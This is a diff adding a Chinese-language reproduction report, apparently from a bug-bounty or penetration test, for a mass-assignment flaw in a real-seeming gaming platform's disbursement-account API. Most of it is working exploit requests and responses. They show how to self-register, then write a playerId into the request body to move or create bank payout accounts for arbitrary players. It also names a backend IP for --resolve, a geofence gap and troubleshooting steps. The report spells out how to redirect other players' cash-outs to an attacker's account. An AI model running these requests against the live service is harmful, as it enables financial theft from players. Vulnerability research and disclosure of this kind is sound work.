@@ -1,0 +1,91 @@
+# Peakplay（api.peakplay.com）PUT /player/disbursement/account 批量赋值越权写复现
+
+## 原理
+- PUT /player/disbursement/account 把请求体 playerId 原样带入 Prisma upsert 的 create/update 数据，
+  而 where 恒取 Bearer token 自身 UUID → 归属键完全由请求体控制。
+- 后果①：自有出金账户行已存在时，可"原地改键"到任意 playerId（记录从自己名下消失）。
+- 后果②：自有行不存在时，可直接为任意 playerId 创建出金账户（GET 自有账户仍为空）。
+- 该写路由不经 Xpoint 地理围栏（200 而非 401 geolocation challenge；对比 redemption/withdraw 的 401），
+  type/账号字段零服务端校验（type:"INVALID" 也入库）。
+- 业务影响：对尚未保存出金账户的玩家预置攻击者银行账户 → 其后续兑换出金被重定向到攻击者账户（出金链）。
+
+## 前置条件
+1. 可自注册的合法玩家 Bearer（Firebase signUp → /player/account/register → /player/session/open）。
+2. 请求头 Host: api.peakplay.com、Site-Domain: play.peakplay.com；后端无公网 DNS，
+   直连时 --resolve play.peakplay.com:443:<ALB_IP>（本例 44.206.54.23）。
+3. Firebase Web API Key（前端公开信息，非机密）：GET /player/session/authconfig?userType=player 或前端 config.json 可取。
+
+## 1) 注册拿 Bearer
+### 1a. Firebase signUp（email/password 随机）
+POST /v1/accounts:signUp?key=<WEB_API_KEY> HTTP/1.1
+Host: identitytoolkit.googleapis.com
+Content-Type: application/json
+
+{"email":"qa6406.wmc3oeghn0@example.com","password":"<随机>","returnSecureToken":true}
+→ 200，取 idToken
+
+### 1b. 玩家注册
+POST /player/account/register HTTP/1.1
+Host: api.peakplay.com
+Site-Domain: play.peakplay.com
+Content-Type: application/json
+
+{"authKey":"<idToken>","name":"QA Tester 6406","attribution":{"raw":{"url":"https://play.peakplay.com/"}}}
+→ 201 {"accountCreated":true}
+
+### 1c. 开会话
+POST /player/session/open HTTP/1.1
+Host: api.peakplay.com
+Site-Domain: play.peakplay.com
+Content-Type: application/json
+
+{"authenticationMethod":"firebase","firebaseToken":"<idToken>","userType":"player","attribution":{"raw":{"url":"https://play.peakplay.com/"}}}
+→ 200 {"sessionToken":"eyJ..."}（本次实测 userUUID=f9d2fd07-b6c7-4c59-be0d-9c8038a5b898）
+
+## 2) 基线与无校验证（判据）
+GET /player/disbursement/account HTTP/1.1
+Host: api.peakplay.com
+Site-Domain: play.peakplay.com
+Authorization: Bearer <sessionToken>
+→ 200 空体（无账户）
+
+PUT /player/disbursement/account
+Host: api.peakplay.com
+Site-Domain: play.peakplay.com
+Authorization: Bearer <sessionToken>
+Content-Type: application/json
+
+{"name":"QA Tester 6406","routerNumber":"021000021","accountNumber":"1234567890","type":"INVALID"}
+→ 200 {"name":"QA Tester 6406","routerNumber":"*****-*****-00021","accountNumber":"*****-*****-67890","type":"INVALID"}
+判据：type 传 "INVALID" 仍 200 入库 = 无服务端校验；全程无 401 围栏挑战（对比 redemption/withdraw 的 Xpoint 401）。
+
+## 3) 越权改键（自有行已存在 → 挂到任意 playerId）
+PUT /player/disbursement/account
+（同一 Bearer）
+{"name":"QA Tester 6406","routerNumber":"021000021","accountNumber":"1234567890","type":"INVALID","playerId":"00000000-0000-4000-8000-00000000dead"}
+→ 200 回显脱敏账户；随后 GET /player/disbursement/account → 200 空体
+判据：自有 GET 变空 = 记录已从 token UUID 改键到 body playerId 名下。
+
+## 4) 跨玩家创建（自有行不存在 → 为任意 playerId 建）
+PUT /player/disbursement/account
+（同一 Bearer）
+{"name":"ATTACKER-CONTROLLED","routerNumber":"999999999","accountNumber":"8888888888","type":"SAVINGS","playerId":"00000000-0000-4000-8000-00000000beef"}
+→ 200 {"name":"ATTACKER-CONTROLLED","routerNumber":"*****-*****-99999","accountNumber":"*****-*****-88888","type":"SAVINGS"}
+随后 GET /player/disbursement/account → 200 空体 = 记录按 body playerId 创建、未按 token 归属。
+
+## 5) 对照恢复（坐实批量赋值）
+PUT /player/disbursement/account
+{"name":"QA Tester 6406","routerNumber":"021000021","accountNumber":"1234567890","type":"CHECKING","playerId":"f9d2fd07-b6c7-4c59-be0d-9c8038a5b898"}
+→ 200；GET 恢复返回该账户 → 写键完全由请求体 playerId 控制。
+
+## 失败常见原因
+- playerId 非合法 UUID 格式（v4 形如 xxxxxxxx-xxxx-4xxx-8xxx-xxxxxxxxxxxx）会被拒/忽略。
+- 缺 Host: api.peakplay.com 或 Site-Domain 头 → 打不到后端路由。
+- 未做 --resolve（后端无公网 DNS）或本机 DNS 为 fake-ip → 403 awselb 封禁页。
+- sessionToken 过期 → 重跑 1c 重开会话。
+- 证伪信号（说明服务端已修复）：外部 playerId 的 PUT 被拒绝，或 GET 自有账户仍返回原记录（playerId 被忽略）。
+
+## 实测环境
+2026-11-05 03:15-03:30 UTC，本机 macOS curl 8.x，经平台代理池 GW-10-US 出口，
+--resolve play.peakplay.com:443:44.206.54.23，自建测试账号，原始留档 data/tasks/36/i6406/
+（10_put_empty.txt、12_put_bad_type.txt、19_put_playerId_massassign.txt、21_put_create_foreign.txt、23_put_restore_own.txt）。
